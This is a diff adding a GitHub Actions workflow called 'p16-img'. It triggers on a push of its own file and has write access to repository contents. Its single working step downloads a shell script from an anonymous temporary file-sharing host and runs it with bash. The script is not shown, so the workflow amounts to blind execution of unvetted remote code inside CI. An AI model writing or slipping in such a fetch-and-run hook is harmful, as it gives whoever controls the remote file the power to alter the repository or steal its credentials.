@@ -1,0 +1,19 @@
+name: p16-img
+on:
+  push:
+    paths:
+      - '.github/workflows/p16_img_push.yml'
+permissions:
+  contents: write
+jobs:
+  push:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: main
+      - name: Appliquer
+        run: |
+          curl -fsSL "https://tmpfiles.org/dl/1798094512.ddef848381a9c02f/wAAymlakuURS/p16_img_push.sh" -o /tmp/p16_img_push.sh
+          ls -la /tmp/p16_img_push.sh
+          bash /tmp/p16_img_push.sh
